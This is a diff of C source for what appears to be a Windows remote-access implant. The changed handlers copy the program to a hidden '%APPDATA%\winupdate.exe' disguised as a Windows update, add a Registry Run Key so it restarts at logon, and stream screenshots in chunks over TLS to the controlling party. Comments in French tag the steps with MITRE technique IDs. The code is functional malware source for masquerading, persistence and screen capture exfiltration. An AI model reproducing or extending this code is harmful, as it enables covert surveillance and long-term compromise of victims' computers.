@@ -334,16 +334,25 @@ int main(void) {
              * Idempotent : une copie precedente est ecrasee. */
             if (strcmp(cmd, "masquerade_install") == 0) {
 #ifdef _WIN32
-                const char *msg =
-                    (masquerade_install() == 0)
-                        ? "[masquerade] installed — %APPDATA%\\winupdate.exe (hidden)\r\n"
-                        : "[masquerade] error — copy failed\r\n";
+                int mrc = masquerade_install();
+                int out_len;
+                if (mrc == 0) {
+                    char mdest[MAX_PATH];
+                    masquerade_dest_path(mdest, sizeof(mdest));
+                    out_len = snprintf(buf, BUFFER_SIZE - 4,
+                                       "[masquerade] installed — %s (hidden)\r\n", mdest);
+                } else {
+                    out_len = snprintf(buf, BUFFER_SIZE - 4,
+                                       "[masquerade] error — copy failed (err %lu)\r\n",
+                                       GetLastError());
+                }
+                SEND_REPLY(c, buf, out_len);
 #else
                 const char *msg = "[masquerade] not supported on this platform\r\n";
-#endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
                 SEND_REPLY(c, buf, out_len);
+#endif
                 continue;
             }
 
@@ -379,24 +388,32 @@ int main(void) {
             /* persist_install — installe la persistance Registry Run Key (T1547.001) */
             if (strcmp(cmd, "persist_install") == 0) {
 #ifdef _WIN32
-                /* Si la copie masquee existe (#30, T1036.003), la Run Key
-                 * pointe dessus : au demarrage, c'est l'exe camoufle de
-                 * %APPDATA% qui est relance, pas l'original du dossier
-                 * de depot. Sinon, on pointe sur l'exe courant. */
                 char pdest[MAX_PATH];
                 int prc;
-                if (masquerade_dest_path(pdest, sizeof(pdest)) == 0 && masquerade_is_installed())
+                const char *target_path;
+                if (masquerade_dest_path(pdest, sizeof(pdest)) == 0 && masquerade_is_installed()) {
                     prc = persist_install_path(pdest);
-                else
+                    target_path = pdest;
+                } else {
+                    char self[MAX_PATH];
+                    GetModuleFileNameA(NULL, self, MAX_PATH);
                     prc = persist_install();
-                const char *msg = (prc == 0) ? "[persist] installed — HKCU\\...\\Run\r\n"
-                                             : "[persist] error — registry write failed\r\n";
+                    target_path = self;
+                }
+                int out_len;
+                if (prc == 0)
+                    out_len = snprintf(buf, BUFFER_SIZE - 4,
+                                       "[persist] installed — %s\r\n", target_path);
+                else
+                    out_len = snprintf(buf, BUFFER_SIZE - 4,
+                                       "[persist] error — registry write failed\r\n");
+                SEND_REPLY(c, buf, out_len);
 #else
                 const char *msg = "[persist] not supported on this platform\r\n";
-#endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
                 SEND_REPLY(c, buf, out_len);
+#endif
                 continue;
             }
 
@@ -436,21 +453,33 @@ int main(void) {
             if (strncmp(cmd, "screenshot", 10) == 0 &&
                 (cmd[10] == '\0' || cmd[10] == ' ')) {
 #ifdef _WIN32
-                const char *spath = (cmd[10] == ' ') ? cmd + 11 : NULL;
-                char *out = screenshot_capture(spath);
-                int out_len;
+                long raw_size = 0;
+                const char *err_msg = NULL;
+                unsigned char *raw = screenshot_capture_raw(&raw_size, &err_msg);
 
-                if (out != NULL) {
-                    out_len = (int)strlen(out);
-                    if (out_len > BUFFER_SIZE - 5)
-                        out_len = BUFFER_SIZE - 5;
-                    memcpy(buf, out, out_len);
-                    free(out);
+                if (raw != NULL && raw_size > 0) {
+                    int hdr_len = snprintf(buf, BUFFER_SIZE,
+                                           "FILE:screenshot.png:%ld\n", raw_size);
+                    tls_send(c, buf, hdr_len);
+
+                    long sent = 0;
+                    while (sent < raw_size) {
+                        int chunk = (raw_size - sent > BUFFER_SIZE)
+                                        ? BUFFER_SIZE : (int)(raw_size - sent);
+                        if (tls_send(c, raw + sent, chunk) <= 0)
+                            break;
+                        sent += chunk;
+                    }
+                    free(raw);
+                    memcpy(buf, "\x00END", 4);
+                    tls_send(c, buf, 4);
                 } else {
-                    out_len = snprintf(buf, BUFFER_SIZE - 4,
-                                       "[screenshot] error — out of memory\r\n");
+                    const char *m = err_msg ? err_msg
+                                            : "[screenshot] error\r\n";
+                    int out_len = (int)strlen(m);
+                    memcpy(buf, m, out_len);
+                    SEND_REPLY(c, buf, out_len);
                 }
-                SEND_REPLY(c, buf, out_len);
 #else
                 const char *msg = "[screenshot] not supported on this platform\r\n";
                 int out_len = (int)strlen(msg);
